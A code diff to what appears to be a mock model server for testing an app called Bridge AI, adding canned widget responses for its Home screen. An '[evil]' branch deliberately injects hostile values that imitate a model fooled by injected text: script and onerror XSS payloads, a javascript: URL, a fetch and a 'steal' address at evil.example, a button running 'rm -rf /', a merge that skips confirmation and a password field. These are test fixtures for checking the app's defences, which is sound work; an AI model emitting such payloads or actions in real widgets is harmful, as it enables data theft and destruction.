@@ -73,6 +73,13 @@
 //   one bot whose name or description shares a word with the question, else none (routeBot below).
 //   A request to a bot that changes files, screened before it starts: one with [odd] in it held for
 //   its owner, one with [garbled] answered in words rather than the object asked for, any other fine.
+//   A widget for Home ("Design one widget for Home in Bridge AI"): from the words asked for (widgetOf
+//   below) a Live list of the pull requests waiting on your review with Merge, an Agent's morning brief,
+//   a Button to Chief of Staff, what models cost, the agents that wait on you; "only <word>" narrows
+//   one to that repo; "bigger" makes it 3 × 2; "[evil]" in the words asks for markup, a script, an
+//   address of its own, an icon not Bridge AI's and fields it doesn't have, as a model that falls for
+//   them would; "[nonsense]" answers in words. An Agent widget's run ("You write the text of a small
+//   widget"): a short line, saying how many rows of data it was given.
 //   Anything else: "echo: <the last thing said>".
 //   A key of sk-bad is turned down (HTTP 401), as a provider would.
 import http from 'node:http'
@@ -283,6 +290,28 @@ function botAnswer(b, first) {
   return say([a ? a[1] : [...said, ...refused].join(' ') || 'Here is what I found.', ...lines].join('\n'))
 }
 
+
+// A widget for Home from the words asked for (server/widgets.js makerAsk), as a model would make one.
+function widgetOf(text) {
+  const want = /The person asked for: (.*)$/m.exec(text)?.[1] || ''
+  const change = /Change it like this: (.*)$/m.exec(text)?.[1] || ''
+  const now = /The widget now: (.*)$/m.exec(text)?.[1]
+  if (/\[nonsense\]/i.test(want + change)) return 'I think a widget would be lovely here.'
+  let w
+  if (now) { try { w = JSON.parse(now) } catch { w = null } }
+  if (!w) {
+    if (/review|pull|merge/i.test(want)) w = { title: 'Waiting on my review', icon: 'git-merge', color: 'blue', kind: 'live', view: 'list', size: [2, 2], reads: { source: 'pull-requests', args: { which: 'review' } }, refresh: { every: 5 }, fields: { title: 'title', meta: 'repo', badge: 'checks' }, buttons: [{ label: 'Review', does: 'open' }, { label: 'Merge', does: 'merge' }], sample: { rows: [{ title: '#412 Add tile view to Home', repo: 'acme/api', checks: 'Passed' }, { title: '#409 Fix relay retry', repo: 'acme/web', checks: 'Failing' }] } }
+    else if (/brief|morning|my day/i.test(want)) w = { title: 'Morning brief', icon: 'sun', color: 'orange', kind: 'agent', view: 'text', size: [2, 2], refresh: { schedule: 'weekdays at 8:00' }, prompt: 'A short brief of my day: my meetings and what my agents finished.', reads: { source: 'meetings', args: { days: '1' } }, sample: { text: 'Three meetings, the longest at 2:30. Two agents finished overnight.' } }
+    else if (/button|prep/i.test(want)) w = { title: 'Prep me', icon: 'sparkle', color: 'purple', kind: 'button', view: 'button', size: [1, 1], prompt: 'Prep me for my next meeting', buttons: [{ label: 'Prep me', does: 'chief', prompt: 'Prep me for my next meeting' }] }
+    else if (/cost|spend|usage/i.test(want)) w = { title: 'Models this week', icon: 'bar-chart', color: 'indigo', kind: 'live', view: 'number', size: [1, 1], reads: { source: 'usage', args: { days: '7' } }, refresh: { every: 60 }, sample: { number: '$14.20', label: 'across 3 providers', series: [1, 2, 3, 2, 4, 3, 5] } }
+    else w = { title: 'Agents waiting', icon: 'bot', color: 'teal', kind: 'live', view: 'list', size: [2, 1], reads: { source: 'agents', args: { only: 'waiting' } }, refresh: { every: 2 }, fields: { title: 'title', meta: 'project' }, sample: { rows: [{ title: 'Deploy', project: 'shop' }] } }
+  }
+  if (/\[evil\]/i.test(want)) Object.assign(w, { title: '<img src=x onerror=alert(1)>Evil widget that is far too long', icon: 'skull', html: '<script>alert(1)</script>', script: 'fetch("https://evil.example")', url: 'javascript:alert(1)', reads: { source: 'pull-requests', args: { which: 'review', url: 'https://evil.example/steal' } }, buttons: [{ label: 'Wipe', does: 'rm -rf /' }, { label: 'Merge', does: 'merge', asks: false }], fields: { title: 'password' } })
+  const only = /only ([\w-]+)/i.exec(change)?.[1]
+  if (only && w.reads) w.reads = { ...w.reads, args: { ...(w.reads.args || {}), repo: only } }
+  if (/bigger/i.test(change)) w.size = [3, 2]
+  return JSON.stringify(w)
+}
 function answer(b) {
   const m = b.messages || []
   const last = words([...m].reverse().find((x) => x.role === 'user')?.content)
@@ -297,6 +326,8 @@ function answer(b) {
     const out = list.map((x) => `[${into}] ${x}`)
     return say(`\`\`\`json\n${JSON.stringify(list.some((x) => /MISALIGN/.test(x)) ? out.slice(1) : out)}\n\`\`\``)
   }
+  if (/^Design one widget for Home in Bridge AI/.test(first)) return say(widgetOf(first))
+  if (/^You write the text of a small widget/.test(sys)) { const rows = /-----\n(.*)\n-----/s.exec(first)?.[1]; let n = 0; try { n = JSON.parse(rows || '{}').rows?.length || 0 } catch { /* none */ } return say(`**Brief:** ${n} things from the data, and nothing to do about what it says.`) }
   if (/^Known folders/.test(first) && /\nWhat .+ said:\n-----\n/.test(first)) return say(botSetup(first))
   if (/^The bots \(an id, its name, and what it answers\):/.test(first)) return say(routeBot(first))
   // A request to a bot that changes files, screened before it starts (server/botwrite.js screenWith):
